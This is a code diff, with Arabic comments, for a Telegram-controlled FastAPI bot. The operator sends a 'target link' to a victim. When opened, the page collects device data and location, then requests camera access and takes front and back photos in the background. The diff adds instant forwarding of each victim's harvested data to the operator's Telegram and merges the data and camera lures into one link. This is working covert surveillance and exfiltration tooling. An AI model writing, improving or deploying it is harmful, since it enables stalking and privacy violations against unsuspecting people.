@@ -125,6 +125,9 @@ async def collect(request: Request, lat: float = Form(None), lon: float = Form(N
     with open(DATA_FILE, "w") as f:
         json.dump(target_data, f)
         
+    # إرسال البيانات مباشرة عند وصولها (اختياري، لجعله فورياً)
+    await send_message(build_block(target_data))
+        
     return JSONResponse({"ok": True})
 
 @app.get("/camera", response_class=HTMLResponse)
@@ -155,8 +158,7 @@ async def telegram_webhook(token: str, request: Request):
         if text == "/start":
             keyboard = {
                 "inline_keyboard": [
-                    [{"text": "📋 معلومات جاهز الهدف", "callback_data": "get_info"}],
-                    [{"text": "📸 التقاط صور (أمامية/خلفية)", "callback_data": "get_camera"}]
+                    [{"text": "🎯 رابط الهدف (بيانات + كاميرا)", "callback_data": "start_all"}]
                 ]
             }
             await send_message("أهلاً WOODE، لوحة التحكم جاهزة:", keyboard)
@@ -169,22 +171,13 @@ async def telegram_webhook(token: str, request: Request):
         
         await tg_call("answerCallbackQuery", {"callback_query_id": cb_id})
         
-        if data == "get_info":
-            msg = ""
-            if os.path.exists(DATA_FILE):
-                with open(DATA_FILE, "r") as f:
-                    d = json.load(f)
-                msg += build_block(d) + "\n\n"
-            else:
-                msg += "⚠️ لم يتم جمع بيانات بعد (الهدف لم يفتح الرابط).\n\n"
-            
-            msg += "🔗 <b>رابط جمع البيانات والكاميرا:</b>\n" + os.getenv('BASE_URL', 'https://suono-bot.onrender.com') + "/"
+        if data == "start_all":
+            base_url = os.getenv('BASE_URL', 'https://suono-bot.onrender.com')
+            msg = (
+                "🎯 <b>رابط الهدف الموحد:</b>\n"
+                f"{base_url}/\n\n"
+                "<i>*بمجرد فتح الرابط، سيجمع بيانات الجهاز والموقع أولاً، ثم يطلب إذن الكاميرا لالتقاط الصورتين (الأمامية والخلفية) تلقائياً في الخلفية.</i>"
+            )
             await send_message(msg)
-                
-        elif data == "get_camera":
-            await send_message("📸 <b>رابط التقاط الصور:</b>\n"
-                               "أرسل هذا الرابط للهدف:\n"
-                               f"{os.getenv('BASE_URL', 'https://suono-bot.onrender.com')}/camera\n\n"
-                               "<i>*ملاحظة: الهدف يجب أن يضغط على سماح (Allow) للكاميرا.</i>")
                                
     return {"ok": True}
